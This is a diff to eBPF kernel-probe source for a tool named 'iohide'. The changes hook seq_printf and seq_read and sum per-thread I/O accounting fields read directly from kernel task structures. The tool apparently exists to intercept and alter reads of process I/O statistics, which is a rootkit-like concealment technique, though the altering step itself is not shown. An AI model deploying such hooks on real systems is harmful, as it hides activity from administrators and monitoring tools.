@@ -124,6 +124,11 @@ static __always_inline int match_comm(struct iohide_cfg *cfg, char *comm)
 SEC("kprobe/seq_printf")
 int BPF_KPROBE(seq_printf_entry)
 {
+    __u32 zero = 0;
+    struct iohide_cfg *cfg = bpf_map_lookup_elem(&cfg_map, &zero);
+    if (!cfg || !cfg->enabled || cfg->use_btf)
+        return 0;
+
     struct user_pt_regs *r = (struct user_pt_regs *)ctx;
     __u64 fmt = 0;
     bpf_probe_read_kernel(&fmt, sizeof(fmt), (void *)&r->regs[1]);
@@ -226,14 +231,64 @@ int BPF_KRETPROBE(seq_read_ret, long ret)
     if (!cfg || !cfg->enabled)
         return 0;
 
-    /* Counters captured by the seq_printf kprobe for this thread. */
-    struct iohide_base *cap = bpf_map_lookup_elem(&captured, &pidtgid);
-    if (!cap)
-        return 0;
+    if (cfg->use_btf) {
+        /* Primary path: BTF offsets -> do_io_accounting(whole=1) sum. */
+        __u64 task = bpf_get_current_task();
+        __u64 leader = task;
+        if (cfg->group_leader_off) {
+            __u64 gl = 0;
+            bpf_probe_read_kernel(&gl, sizeof(gl), (void *)(task + cfg->group_leader_off));
+            if (gl)
+                leader = gl;
+        }
 #pragma unroll
-    for (int i = 0; i < IOHIDE_NFIELDS; i++)
-        s->vals[i] = cap->v[i];
-    bpf_map_delete_elem(&captured, &pidtgid);
+        for (int i = 0; i < IOHIDE_NFIELDS; i++)
+            s->vals[i] = 0;
+
+        if (cfg->signal_off && cfg->signal_ioac_off) {
+            __u64 sig = 0;
+            bpf_probe_read_kernel(&sig, sizeof(sig), (void *)(leader + cfg->signal_off));
+            if (sig) {
+#pragma unroll
+                for (int i = 0; i < IOHIDE_NFIELDS; i++) {
+                    __u64 v = 0;
+                    bpf_probe_read_kernel(&v, sizeof(v),
+                        (void *)(sig + cfg->signal_ioac_off + cfg->field_off[i]));
+                    s->vals[i] += v;
+                }
+            }
+        }
+
+        __u64 grp_head = leader + cfg->thread_group_off;
+        __u64 cur = leader;
+        for (int it = 0; it < 64; it++) {
+            if (!cur)
+                break;
+#pragma unroll
+            for (int i = 0; i < IOHIDE_NFIELDS; i++) {
+                __u64 v = 0;
+                bpf_probe_read_kernel(&v, sizeof(v),
+                    (void *)(cur + cfg->ioac_off + cfg->field_off[i]));
+                s->vals[i] += v;
+            }
+            if (!cfg->thread_group_off)
+                break;
+            __u64 next = 0;
+            bpf_probe_read_kernel(&next, sizeof(next), (void *)(cur + cfg->thread_group_off));
+            if (!next || next == grp_head)
+                break;
+            cur = next - cfg->thread_group_off;
+        }
+    } else {
+        /* Fallback path (no BTF): values captured from seq_printf. */
+        struct iohide_base *cap = bpf_map_lookup_elem(&captured, &pidtgid);
+        if (!cap)
+            return 0;
+#pragma unroll
+        for (int i = 0; i < IOHIDE_NFIELDS; i++)
+            s->vals[i] = cap->v[i];
+        bpf_map_delete_elem(&captured, &pidtgid);
+    }
 
     __u32 mode = cfg->io_mode;
     if (mode == 0) {
